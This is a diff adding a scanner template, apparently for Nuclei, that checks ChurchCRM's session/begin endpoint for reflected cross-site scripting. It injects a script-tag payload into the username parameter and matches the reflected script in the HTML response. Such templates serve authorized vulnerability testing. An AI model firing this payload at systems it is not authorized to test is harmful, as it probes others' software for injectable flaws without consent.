@@ -1,0 +1,21 @@
+id: churchcrm-xss
+info:
+  name: ChurchCRM - Cross-Site Scripting
+  severity: medium
+  tags:
+  - churchcrm
+  - xss
+  - crm
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/session/begin?username=%22%3E%3Cscript%3Ealert(document.domain)%3C/script%3E'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(to_lower(content_type), "text/html")
+    - contains_all(tolower(body), "<script>alert(document.domain)</script>", "churchcrm")
+    condition: and
